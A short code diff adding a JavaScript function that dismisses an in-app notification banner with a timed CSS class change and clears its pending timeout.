@@ -2280,6 +2680,14 @@ window.handleNotificationTap = function () {
   banner.classList.add('dismissing');
   setTimeout(() => banner.classList.remove('visible', 'dismissing'), 300);
 
+  if (notifTimeout) clearTimeout(notifTimeout);
+};
+
+window.dismissNotification = function() {
+  const banner = document.getElementById('app-notification');
+  if (!banner) return;
+  banner.classList.add('dismissing');
+  setTimeout(() => banner.classList.remove('visible', 'dismissing'), 300);
   if (notifTimeout) clearTimeout(notifTimeout);
 };
 
